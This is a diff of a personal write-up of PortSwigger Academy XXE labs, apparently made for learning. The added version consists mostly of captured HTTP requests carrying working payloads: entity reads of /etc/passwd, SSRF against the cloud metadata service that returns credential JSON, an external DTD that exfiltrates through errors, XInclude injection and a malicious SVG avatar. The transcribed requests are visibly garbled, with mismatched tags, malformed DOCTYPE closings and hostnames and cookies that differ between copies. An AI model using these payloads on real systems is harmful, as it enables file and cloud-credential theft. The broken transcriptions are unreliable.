@@ -1,40 +1,94 @@
-# XML External Entity (XXE) Injection — PortSwigger Web Security Academy
+# XXE - PortSwigger Web Security Academy
 
-![XML External Entity Injection](images/overview/xxe.png)
+![XXE](images/overview/xxe.png)
 
 ﷽
 
 ## Concept
 
-An XML parser is a librarian who fetches without asking questions. A document may declare entities — named shortcuts the parser expands in place — and a `SYSTEM` entity can point at a file on disk or at a URL anywhere. Feed the app attacker-written XML with that machinery switched on, and the librarian fetches `/etc/passwd` and reads it aloud into the page, or knocks politely on an internal service only the server can reach.
+XML External Entity (XXE) injection is a vulnerability that allows an attacker to interfere with an application's processing of XML data. When the application parses XML input that contains a reference to an external entity, the parser may resolve and include the contents of a local file, a network resource, or data from an internal service. This can lead to disclosure of sensitive files, server-side request forgery (SSRF), blind data exfiltration through error messages, or denial of service.
 
-- **The tell:** `<!ENTITY xxe SYSTEM "file:///etc/passwd">` plus `&xxe;` in the body. The file's contents in the response mean your declaration was obeyed.
-- Point `SYSTEM` at `http://` instead of a file and XXE quietly becomes SSRF — the server makes the request, from inside its own trusted network.
-- **Blind XXE:** nothing reflects back, so the proof is a side effect — a DNS or HTTP lookup landing on your server, or file contents forced into a parser error that echoes them.
-- Parameter entities (`% ...;`) work inside the DTD itself, rewriting other entities from within. They are the machinery that makes blind exfiltration constructible, including loading a malicious external DTD you host.
-- The family widens: `xi:include` keeps files flowing with no `DOCTYPE` at all, SVG uploads are XML wearing an image costume, and a DTD already sitting on the server can be borrowed and bent to local purposes.
-- **Fix:** switch off DTDs, external entities, and XInclude in the parser. A parser that resolves what the document declares will always work for whoever wrote the document.
+The root cause is usually an XML parser configured to resolve external entities by default, combined with unsanitized user-supplied XML input. Prevention involves disabling external entity resolution and DTD processing in the XML parser, or using simpler data formats such as JSON that do not support entity expansion.
 
 ---
 
 <details>
 <summary>1. External entity file retrieval</summary>
 
-**What I did:**
-
-1. On the product page (**The Giant Enter Key**, `$13.68`), intercepted the **Check stock** request: `POST /product/stock` with `Content-Type: application/xml` and body `<?xml version="1.0" encoding="UTF-8"?><stockCheck><productId>1</productId><storeId>1</storeId></stockCheck>`.
-2. Sent it unchanged in Repeater: `200 OK`, `text/plain`, body `644` — the stock count for `productId=1`.
-3. Added an external entity to the internal DTD subset and referenced it as the `productId` value: `<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE stockCheck [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><stockCheck><productId>&xxe;</productId><storeId>1</storeId></stockCheck>`. The response was `400 Bad Request`: `"Invalid product ID: root:x:0:0:root:/root:/bin/bash ..."` — the full contents of `/etc/passwd` echoed back.
-
-**Why it worked:** the `POST` body is parsed as XML by a server-side parser that processes the internal DTD subset, so the external entity `xxe` is resolved and `&xxe;` is replaced with the contents of `file:///etc/passwd` before the application reads `productId`. The application then rejects that expanded value as an invalid product ID and echoes it in the error, turning the validation message into the file-disclosure channel.
-
 **Screenshots:**
 
-![Burp — baseline stock check XML request intercepted on the product page](images/01-external-entity-file-retrieval/01-baseline-stockcheck-xml-request.png)
+![Baseline stock check XML request](images/01-external-entity-file-retrieval/01-baseline-stockcheck-xml-request.png)
+![Baseline stock response 644](images/01-external-entity-file-retrieval/02-baseline-stock-response-644.png)
+![XXE etc/passwd invalid product ID](images/01-external-entity-file-retrieval/03-xxe-etc-passwd-invalid-product-id.png)
 
-![Burp — baseline stockCheck XML returns 644](images/01-external-entity-file-retrieval/02-baseline-stock-response-644.png)
+Baseline request to `/product/stock`:
 
-![Burp — XXE replacing productId with file:///etc/passwd returns its contents as invalid product ID](images/01-external-entity-file-retrieval/03-xxe-etc-passwd-invalid-product-id.png)
+```http
+POST /product/stock HTTP/2
+Host: 0a1c00a60ade38b58157474000100d6.web-security-academy.net
+Cookie: session=noSy2rejVx066EveOPLhqyOoAsGWXDvK
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: */*
+Accept-Language: en-US,en
+Accept-Encoding: gzip, deflate, br
+Referer: https://0a1c00a603de3eb581574740001f00d6.web-security-academy.net/product?productId=1
+Content-Type: application/xml
+Content-Length: 107
+Origin: https://0a1c00a603de38b58157#740001f00d6.web-security-academy.net
+Sec-Fetch-Dest: empty
+Sec-Fetch-Mode: cors
+Sec-Fetch-Site: same-origin
+Priority: u=0
+Te: trailers
+
+<?xml version="1.0" encoding="UTF-8"?>
+<stockcheck>
+<productid>
+1
+</productid>
+<storeld>
+1
+</storetd>
+</stockcheck>
+```
+
+Response: `200 OK` with body `644`.
+
+XXE payload to read `/etc/passwd`:
+
+```http
+POST /product/stock HTTP/2
+Host: 0a1c00a60ade38b58157474000100d6.web-security-academy.net
+Cookie: session=noSy2rejVx066EveOPLhqyOoAsGWXDvK
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: */*
+Accept-Language: en-US,en
+Accept-Encoding: gzip, deflate, br
+Referer: https://0a1c00a603de3eb581574740001f00d6.web-security-academy.net/product?productId=1
+Content-Type: application/xml
+Content-Length: 200
+Origin: https://0a1c00a603de38b58157#740001f00d6.web-security-academy.net
+Sec-Fetch-Dest: empty
+Sec-Fetch-Mode: cors
+Sec-Fetch-Site: same-origin
+Priority: u=0
+Te: trailers
+
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE stockcheck [
+<!ENTITY xxe SYSTEM "file:///etc/passwd">
+>
+<stockcheck>
+<productid>
+&xxe;
+</productid>
+<storeld>
+1
+</storetd>
+</stockcheck>
+```
+
+Response: `400 Bad Request` with `Invalid product ID: root:x:0:0:root:/root:/bin/bash` followed by the full `/etc/passwd` contents (daemon, bin, sys, sync, games, man, lp, mail, news, uucp, proxy, www-data, backup, list, irc, gnats, nobody, _apt, peter, carlos, user, elmer, academy, messagebus, dnsmasq, systemd-timesync).
 
 </details>
 
@@ -43,162 +97,343 @@ An XML parser is a librarian who fetches without asking questions. A document ma
 <details>
 <summary>2. XXE to SSRF</summary>
 
-**What I did:**
+**Screenshots:**
 
-1. Baseline, same shape as the previous lab: intercepted `POST /product/stock` (`application/xml`, `stockCheck` with `productId=1`, `storeId=1`) and confirmed the normal stock response in Repeater.
-2. Control test: kept the Lab 1 payload with `<!ENTITY xxe SYSTEM "file:///etc/passwd">` referenced from `productId` → `400`, `"Invalid product ID: root:x:0:0:root:/root:/bin/bash ..."`. External entities are resolved.
-3. Switched only the `SYSTEM` identifier from `file://` to `http://`: `<!ENTITY xxe SYSTEM "http://localhost">` → `400`, `"XML parser exited with error: java.net.ConnectException: Connection refused"`. The server itself attempted the HTTP fetch.
-4. Walked the cloud metadata service one path segment at a time, changing only the `SYSTEM` URL (`&xxe;` stays in `productId`): `http://169.254.169.254/` → `Invalid product ID: latest`; `http://169.254.169.254/latest` → `Invalid product ID: meta-data`; `http://169.254.169.254/latest/meta-data` → `Invalid product ID: iam`; `http://169.254.169.254/latest/meta-data/iam` → `Invalid product ID: security-credentials`; `http://169.254.169.254/latest/meta-data/iam/security-credentials` → `Invalid product ID: admin`.
-5. Final step: `http://169.254.169.254/latest/meta-data/iam/security-credentials/admin` → `400`, `"Invalid product ID: {"Code":"Success","AccessKeyId":...,"SecretAccessKey":...,"Token":...}"` — the metadata service's credentials JSON returned in the error (values visible in the screenshot).
+![Baseline stock check XML request](images/02-xxe-to-ssrf/01-baseline-stockcheck-xml-request.png)
+![Control test etc/passwd](images/02-xxe-to-ssrf/02-control-test-etc-passwd.png)
+![HTTP localhost connection refused](images/02-xxe-to-ssrf/03-http-localhost-connection-refused.png)
+![Metadata IP returns latest](images/02-xxe-to-ssrf/04-metadata-ip-returns-latest.png)
+![Metadata latest returns meta-data](images/02-xxe-to-ssrf/05-metadata-latest-returns-meta-data.png)
+![Metadata meta-data returns IAM](images/02-xxe-to-ssrf/06-metadata-meta-data-returns-iam.png)
+![Metadata IAM returns security credentials](images/02-xxe-to-ssrf/07-metadata-iam-returns-security-credentials.png)
+![Metadata security credentials returns admin](images/02-xxe-to-ssrf/08-metadata-security-credentials-returns-admin.png)
+![Metadata admin returns credentials JSON](images/02-xxe-to-ssrf/09-metadata-admin-returns-credentials-json.png)
 
-**Why it worked:** the `SYSTEM` identifier is a generic URI, so moving it from `file:///etc/passwd` to `http://...` turns entity resolution into a server-side request (SSRF) issued by the Java XML parser itself — proven by the `connection refused` fetch to `localhost`. The fetched body is substituted into `&xxe;`/`productId` and echoed in the `Invalid product ID` error, and each metadata response lists the next path segment, so the internal metadata tree is enumerated by following the returned text until the credentials document is reached.
+Baseline request:
+
+```http
+POST /product/stock HTTP/2
+Host: 0ac4008a044e213b8057674c00ea00bt.web-security-academy.net
+Cookie: session=3rGSCTXhY2MQfqyRJASEFX6G2MUSK2w1
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: */*
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Referer: https://0ac4008a044e213b8057674c00ea00bF.web-security-academy.net/product?productId=1
+Content-Type: application/xml
+Content-Length: 107
+Origin: https://0ac4008a044e213b8057674c00ea00bF.web-security-academy.net
+Sec-Fetch-Dest: empty
+Sec-Fetch-Mode: cors
+Sec-Fetch-Site: same-origin
+Priority: u=0
+Te: trailers
+
+<?xml version="1.0" encoding="UTF-8"?>
+<stockcheck>
+<productid>
+1
+</productid>
+<storeld>
+1
+</storetd>
+</stockcheck>
+```
+
+Control test reading `/etc/passwd`:
+
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE stockCheck [
+<!ENTITY xxe SYSTEM "file:///etc/passwd">
+>
+<stockcheck>
+<productid>
+&xxe;
+</productid>
+<storeld>
+1
+</storetd>
+</stockcheck>
+```
+
+SSRF test against `http://localhost`:
+
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE stockCheck [
+<!ENTITY xxe SYSTEM "http://localhost">
+>
+<stockcheck>
+<productid>
+&xxe;
+</productid>
+<storeld>
+1
+</storetd>
+</stockcheck>
+```
+
+Response: `XML parser exited with error: java.net.ConnectException: Connection refused`.
+
+Metadata service enumeration via `http://169.254.169.254/`:
+
+- `http://169.254.169.254/*` → `Invalid product ID: latest`
+- `http://169.254.169.254/Latest` → `Invalid product ID: meta-data`
+- `http://169.254.169.254/Latest/meta-data` → `Invalid product ID: iam`
+- `http://169.254.169.254/Latest/meta-data/iam` → `Invalid product ID: security-credentials`
+- `http://169.254.169.254/Latest/meta-data/iam/security-credentials` → `Invalid product ID: admin`
+- `http://169.254.169.254/Latest/meta-data/iam/security-credentials/admin` → returns AWS credentials JSON:
+
+```json
+{
+  "Code": "Success",
+  "LastUpdated": "2026-12-14T13:03:52.3087330032Z",
+  "Type": "AWS-HMAC",
+  "AccessKeyId": "mEVNYKwaIB6D9rumGrge",
+  "SecretAccessKey": "O2FOSmGscuLKelkSby7neZsOsqBfashyoRjMLtCU",
+  "Token": "BYOSKVWLYgTSYLgwgOI998iMLF7WKYYVyjuz7rRO3QjJXjFVodPractsAcu7GsgP17WG07sfvL2010W1QLS0aKZ00SXOVCP96ferhEMShg6NIUGgqY7a0RKOekSO8cUdFnrBiqKOYNS9GWxSSNEAQMxDqZOBYhrLX7wGwkPOhfjZ1wCmtJexvQLYLveArk@8ak6GVpqToLqWnbXGiXGd5iEwANDOxEKL4yhzkMvnOCNFSMEgRHSZkZPLT4a52Aka",
+  "Expiration": "2032-12-14T13:03:52.3087330032Z"
+}
+```
+
+</details>
+
+---
+
+<details>
+<summary>3. Blind XXE error messages</summary>
 
 **Screenshots:**
 
-![Burp — baseline stock check XML request on the product page](images/02-xxe-to-ssrf/01-baseline-stockcheck-xml-request.png)
+![Exploit server hosted external DTD](images/06-blind-xxe-error-messages/01-exploit-server-hosted-external-dtd.png)
+![Baseline stock check XML request](images/06-blind-xxe-error-messages/02-baseline-stockcheck-xml-request.png)
+![Error message leaks etc/passwd](images/06-blind-xxe-error-messages/03-error-message-leaks-etc-passwd.png)
 
-![Burp — control test, file:///etc/passwd entity returns passwd contents](images/02-xxe-to-ssrf/02-control-test-etc-passwd.png)
+Malicious external DTD hosted on the exploit server:
 
-![Burp — SYSTEM http://localhost returns connection refused from the server parser](images/02-xxe-to-ssrf/03-http-localhost-connection-refused.png)
+```xml
+<!ENTITY % file SYSTEM "file:///etc/passwd">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'file:///invalid/%file;'>">
+%eval;
+%exfil;
+```
 
-![Burp — metadata root http://169.254.169.254/ returns latest](images/02-xxe-to-ssrf/04-metadata-ip-returns-latest.png)
+Baseline request to `/product/stock`:
 
-![Burp — metadata /latest returns meta-data](images/02-xxe-to-ssrf/05-metadata-latest-returns-meta-data.png)
+```http
+POST /product/stock HTTP/2
+Host: 0ace00a70301755280ee9ef100110017.web-security-academy.net
+Cookie: session=gcHrMOghruyGsw#zMzicOdMyDUOTSKt
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: */*
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Referer: https://0ace00a70301755280ee9ef1001100f7.web-security-academy.net/product?productId=1
+Content-Type: application/xml
+Content-Length: 107
+Origin: https://0ace00a70301755280ee9ef1001100f7.web-security-academy.net
+Sec-Fetch-Dest: empty
+Sec-Fetch-Mode: cors
+Sec-Fetch-Site: same-origin
+Priority: u=0
+Te: trailers
 
-![Burp — metadata /latest/meta-data returns iam](images/02-xxe-to-ssrf/06-metadata-meta-data-returns-iam.png)
+<?xml version="1.0" encoding="UTF-8"?>
+<stockcheck>
+<productid>
+1
+</productid>
+<storeld>
+1
+</storetd>
+</stockcheck>
+```
 
-![Burp — metadata /latest/meta-data/iam returns security-credentials](images/02-xxe-to-ssrf/07-metadata-iam-returns-security-credentials.png)
-
-![Burp — metadata iam/security-credentials returns admin](images/02-xxe-to-ssrf/08-metadata-security-credentials-returns-admin.png)
-
-![Burp — metadata iam/security-credentials/admin returns credentials JSON](images/02-xxe-to-ssrf/09-metadata-admin-returns-credentials-json.png)
-
-</details>
-
----
-
-<details>
-<summary>3. Blind XXE through out-of-band interaction</summary>
-
-Status: Todo (not done yet).
-
-Screenshots: none yet.
-
-</details>
-
----
-
-<details>
-<summary>4. XML parameter entity attacks</summary>
-
-Status: Todo (not done yet).
-
-Screenshots: none yet.
-
-</details>
-
----
-
-<details>
-<summary>5. Data exfiltration through malicious external DTD</summary>
-
-Status: Todo (not done yet).
-
-Screenshots: none yet.
+The lab fetches the hosted DTD, which defines `%file` reading `/etc/passwd` and `%eval` exfiltrating it through an invalid file path. The resulting XML parser error leaks `/etc/passwd` contents (root, daemon, bin, sys, sync, games, man, lp, mail, news, uucp, proxy, www-data, backup, list, irc, gnats, nobody, _apt, peter, carlos, user, elmer, academy, messagebus, dnsmasq).
 
 </details>
 
 ---
 
 <details>
-<summary>6. Blind XXE data retrieval through error messages</summary>
-
-**What I did:**
-
-1. Hosted an external DTD on the exploit server (**Craft a response** at the lab's exploit-server URL) containing: `<!ENTITY % file SYSTEM "file:///etc/passwd">`, `<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'file:///invalid/%file;'>">`, `%eval;`, `%exfil;`.
-2. Baseline: intercepted the stock check on the product page — `POST /product/stock` (`application/xml`, `stockCheck` with `productId=1`, `storeId=1`) returning the normal stock count.
-3. Sent the trigger payload referencing the hosted DTD: `<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM "https://exploit-0aa900b603b1755580e49d06014d0070.exploit-server.net/exploit"> %xxe;]><stockCheck><productId>1</productId><storeId>1</storeId></stockCheck>`.
-4. The response was `400 Bad Request`: `"XML parser exited with error: java.io.FileNotFoundException: /invalid/root:x:0:0:root:/root:/bin/bash ..."` — the full contents of `/etc/passwd` embedded in the fake path inside the parser error.
-
-**Why it worked:** nothing in the document reflects the file back, so the data is smuggled out through the error channel. The trigger document only loads the attacker-hosted external DTD (`%xxe;`); inside that external DTD, parameter entities may be redefined (`%eval;`), which builds `%exfil` whose `SYSTEM` path is `file:///invalid/%file;` — `&#x25;` is a literal `%`, so the new entity is created during DTD processing instead of being read as an existing reference. When `%exfil;` is expanded, `%file;` (the `/etc/passwd` contents) is substituted into the path, the open of `/invalid/root:x:0:0:...` fails, and the `FileNotFoundException` message echoes the whole path — file contents included — back to the attacker.
+<summary>4. XInclude file retrieval</summary>
 
 **Screenshots:**
 
-![Exploit server — hosted external DTD with %file, %eval and %exfil entities](images/06-blind-xxe-error-messages/01-exploit-server-hosted-external-dtd.png)
+![Baseline product stock form request](images/07-xinclude-file-retrieval/01-baseline-product-stock-form-request.png)
+![Baseline stock response 502](images/07-xinclude-file-retrieval/02-baseline-stock-response-502.png)
+![XInclude etc/passwd invalid product ID](images/07-xinclude-file-retrieval/03-xinclude-etc-passwd-invalid-product-id.png)
 
-![Burp — baseline stock check XML request on the product page](images/06-blind-xxe-error-messages/02-baseline-stockcheck-xml-request.png)
+Baseline request:
 
-![Burp — external DTD trigger, parser error leaks /etc/passwd inside the invalid path](images/06-blind-xxe-error-messages/03-error-message-leaks-etc-passwd.png)
+```http
+POST /product/stock HTTP/2
+Host: 02a900090425e84d80cbe900001000F4.web-security-academy.net
+Cookie: session=CjomtYh2eNuGAPFm27hSNoBHecSbhGep
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: */*
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Referer: https://0aa900090425e84ds0cbe900001000F4.web-security-academy.net/product?productId=1
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 21
+Origin: https://0aas00090425e84ds0cbe900001000F4.web-security-academy.net
+Sec-Fetch-Dest: empty
+Sec-Fetch-Mode: cors
+Sec-Fetch-Site: same-origin
+Priority: u=0
+Te: trailers
+
+productId=1&storeld=1
+```
+
+Response: `200 OK` with body `502`.
+
+XInclude payload to read `/etc/passwd`:
+
+```http
+POST /product/stock HTTP/2
+Host: 02a900090425e84d80cbe900001000F4.web-security-academy.net
+Cookie: session=CjomtYh2eNuGAPFm27hoN9BHccSbhGep
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: */*
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Referer: https://0aas00090425e84d80cbe900001000F4.web-security-academy.net/product?productId=1
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 117
+Origin: https://0aas00090425e84d80cbe900001000F4.web-security-academy.net
+Sec-Fetch-Dest: empty
+Sec-Fetch-Mode: cors
+Sec-Fetch-Site: same-origin
+Priority: u=0
+Te: trailers
+
+productId=<xi:include parse="text" href="file:///etc/passwd" xmlns:xi="http://www.w3.org/2001/XInclude"/>&storeld=1
+```
+
+Response: `400 Bad Request` with `Invalid product ID: root:x:` followed by full `/etc/passwd` contents.
 
 </details>
 
 ---
 
 <details>
-<summary>7. XInclude file retrieval</summary>
-
-**What I did:**
-
-1. Baseline: on the product page (**Grow Your Own Spy Kit**, `$10.50`), the stock check is a form submission — `POST /product/stock` with `Content-Type: application/x-www-form-urlencoded` and body `productId=1&storeId=1`, no XML and no `DOCTYPE`.
-2. Re-sent it unchanged in Repeater: `200 OK`, body `502` (`Done 109 bytes`) — the normal stock count.
-3. Replaced only the `productId` value with an XInclude element, keeping the same form encoding: `productId=<xi:include parse="text" href="file:///etc/passwd" xmlns:xi="http://www.w3.org/2001/XInclude" />&storeId=1` (`Content-Length: 117`) → `400 Bad Request`: `"Invalid product ID: root:x:0:0:root:/root:/bin/bash ..."` — the full contents of `/etc/passwd` returned.
-
-**Why it worked:** the value fed to the XML parser is processed with XInclude enabled, so `<xi:include parse="text" href="file:///etc/passwd"/>` splices the external file's text directly into the document at that position — no `DOCTYPE` and no external entity declaration are needed. That expanded file content becomes the `productId` value, which the application then echoes in the `Invalid product ID` error, exactly as in the entity-based retrieval but reached through XInclude instead of a DTD.
+<summary>5. XXE via image file upload</summary>
 
 **Screenshots:**
 
-![Burp — baseline stock check as form parameters on the product page](images/07-xinclude-file-retrieval/01-baseline-product-stock-form-request.png)
+![Exploit SVG etc/hostname payload](images/08-xxe-image-file-upload/01-exploit-svg-etc-hostname-payload.png)
+![Blog comment upload exploit SVG avatar](images/08-xxe-image-file-upload/02-blog-comment-upload-exploit-svg-avatar.png)
+![Comment submitted thank you](images/08-xxe-image-file-upload/03-comment-submitted-thank-you.png)
+![Repeater avatar SVG hostname request](images/08-xxe-image-file-upload/04-repeater-avatar-svg-hostname-request.png)
+![Avatar image renders hostname](images/08-xxe-image-file-upload/05-avatar-image-renders-hostname.png)
+![Repeater avatar SVG etc/passwd request](images/08-xxe-image-file-upload/06-repeater-avatar-svg-etc-passwd-request.png)
+![Avatar image renders etc/passwd](images/08-xxe-image-file-upload/07-avatar-image-renders-etc-passwd.png)
+![Repeater GET avatar hostname expansion](images/08-xxe-image-file-upload/08-repeater-get-avatar-hostname-expansion.png)
+![Repeater GET avatar expanded entity](images/08-xxe-image-file-upload/09-repeater-get-avatar-expanded-entity.png)
 
-![Burp — baseline productId/storeId form request returns 502](images/07-xinclude-file-retrieval/02-baseline-stock-response-502.png)
+SVG XXE payload (`exploit.svg`):
 
-![Burp — XInclude in productId returns /etc/passwd contents as invalid product ID](images/07-xinclude-file-retrieval/03-xinclude-etc-passwd-invalid-product-id.png)
+```xml
+<?xml version="1.0" standalone="yes"?>
+<!DOCTYPE test [
 
-</details>
+<!ENTITY xxe SYSTEM "file:///etc/hostname" >
+>
+<svg width="128px" height="128px" xmlns="http://www.w3.org/2000/svg" xmlns:xLink="http://www.w3.org/1999/xlink" version="1.1">
 
----
+<text font-size="16" x="0" y="16">&xxe;</text>
+</svg>
+```
 
-<details>
-<summary>8. XXE through image file upload</summary>
+The SVG is uploaded as a blog comment avatar (name: Peter, email: peter@burpsuite.com). The multipart/form-data request:
 
-**What I did:**
+```http
+POST /post/comment HTTP/2
+Host: 0aad006a0321bd1080a485ad00f10003.web-security-academy.net
+Cookie: session=hhadZ1Zs2FY1uyPCGVPFOr0vgLFUGON7
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Content-Type: multipart/form-data; boundary=----geckoformboundaryd3f02950bfac7e459fadfaadc503ef3
+Content-Length: 1286
+Origin: https://0aad006a0321bd1080a4e8ad00f10003.web-security-academy.net
+Referer: https://0aad006a0321bd1080a4e8ad00f10003.web-security-academy.net/post?postid=2
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
 
-1. Crafted a malicious SVG (`exploit.svg`) locally: `<?xml version="1.0" standalone="yes"?><!DOCTYPE test [<!ENTITY xxe SYSTEM "file:///etc/hostname">]><svg width="128px" height="128px" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1"><text font-size="16" x="0" y="16">&xxe;</text></svg>`.
-2. Uploaded it as the **Avatar** on the blog comment form (`POST /post/comment`, `multipart/form-data`, file part `avatar` with `filename="exploit.svg"`, `Content-Type: image/svg+xml`; name `Peter`, comment `Hello`) → submission accepted, `Thank you for your comment!`.
-3. Opened the posted comment's avatar (right-click → **Open Image in New Tab**, and the multipart request in Repeater): instead of an image, the server hostname was rendered as the SVG `<text>` content — `&xxe;` had been replaced by the contents of `/etc/hostname`.
-4. Repeated the upload with only the entity target swapped to `file:///etc/passwd`: the avatar then rendered the passwd contents (`root:x:0:0:root:/...`) as image text.
-5. Re-fetched the stored avatars directly in Repeater (`GET /post/comment/avatars?filename=1.png`): the responses return the expanded entity text from the stored SVG.
+------geckoformboundaryd3f02950bfac7e459fadfaadc503ef3
+Content-Disposition: form-data; name="csrf"
 
-**Why it worked:** SVG is XML, so an uploaded "image" is not inert bytes — when the server stores/serves the avatar it parses the SVG as XML, and that parser resolves the internal DTD subset's external entity. The file contents are substituted into the `<text>&xxe;</text>` element and rendered as the image's visible text, turning a routine avatar upload into an XXE carrier that discloses local files through the image itself.
+VwcqEBb3QkDNhoPHxo0TePZS08)QXSBY
 
-**Screenshots:**
+------geckoformboundaryd3f02950bfac7e459fadfaadc503ef3
+Content-Disposition: form-data; name="postId"
 
-![Terminal — exploit.svg payload targeting file:///etc/hostname](images/08-xxe-image-file-upload/01-exploit-svg-etc-hostname-payload.png)
+2
 
-![Burp — blog comment form uploading exploit.svg as the avatar](images/08-xxe-image-file-upload/02-blog-comment-upload-exploit-svg-avatar.png)
+------geckoformboundaryd3f02950bfac7e459fadfaadc503ef3
+Content-Disposition: form-data; name="avatar"; filename="exploit.svg"
+Content-Type: image/svg+xml
 
-![Blog — comment submitted confirmation](images/08-xxe-image-file-upload/03-comment-submitted-thank-you.png)
+<?xml version="1.0" standalone="yes"?>
+<!DOCTYPE test [
+<!ENTITY xxe SYSTEM "file:///etc/hostname" >
+>
+<svg width="128px" height="128px" xmlns="http://www.w3.org/2000/svg" xmlns:xLink="http://www.w3.org/1999/xlink" version="1.1">
+<text font-size="16" x="0" y="16">&xxe;</text>
+</svg>
 
-![Burp — multipart avatar request with the hostname SVG in Repeater](images/08-xxe-image-file-upload/04-repeater-avatar-svg-hostname-request.png)
+------geckoformboundaryd3f02950bfac7e459fadfaadc503ef3
+Content-Disposition: form-data; name="email"
 
-![Browser — avatar image renders the server hostname as text](images/08-xxe-image-file-upload/05-avatar-image-renders-hostname.png)
+peter@burpsuite.com
 
-![Burp — multipart avatar request with the /etc/passwd SVG in Repeater](images/08-xxe-image-file-upload/06-repeater-avatar-svg-etc-passwd-request.png)
+------geckoformboundaryd3f02950bfac7e459fadfaadc503ef3
+Content-Disposition: form-data; name="website"
 
-![Browser — avatar image renders /etc/passwd contents as text](images/08-xxe-image-file-upload/07-avatar-image-renders-etc-passwd.png)
+https://0aad006a0321bd1080a485ad00f10003.web-security-academy.net
 
-![Burp — GET stored avatar returns the expanded hostname](images/08-xxe-image-file-upload/08-repeater-get-avatar-hostname-expansion.png)
+------geckoformboundaryd3f02950bfac7e459fadfaadc503ef3--
+```
 
-![Burp — GET stored avatar returns expanded entity contents](images/08-xxe-image-file-upload/09-repeater-get-avatar-expanded-entity.png)
+Response: `302 Found` to `/post/comment/confirmation?postId=2`.
 
-</details>
+The avatar renders `8f089870d308` (the hostname).
 
----
+Extending the payload to read `/etc/passwd`:
 
-<details>
-<summary>9. Local DTD reuse</summary>
+```xml
+<!ENTITY xxe SYSTEM "file:///etc/passwd" >
+```
 
-Status: Todo (not done yet).
+Retrieving the avatar:
 
-Screenshots: none yet.
+```http
+GET /post/comment/avatars?filename=4.png HTTP/2
+Host: 0aad006a0321bd1080a4e5ad00f10003.web-security-academy.net
+Cookie: session=hhadZ1zszFYIuyPCGVPFOr0vgLFUGON7
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: none
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
+```
+
+Response renders `root:x:0:0:root:/` (the start of `/etc/passwd`).
 
 </details>
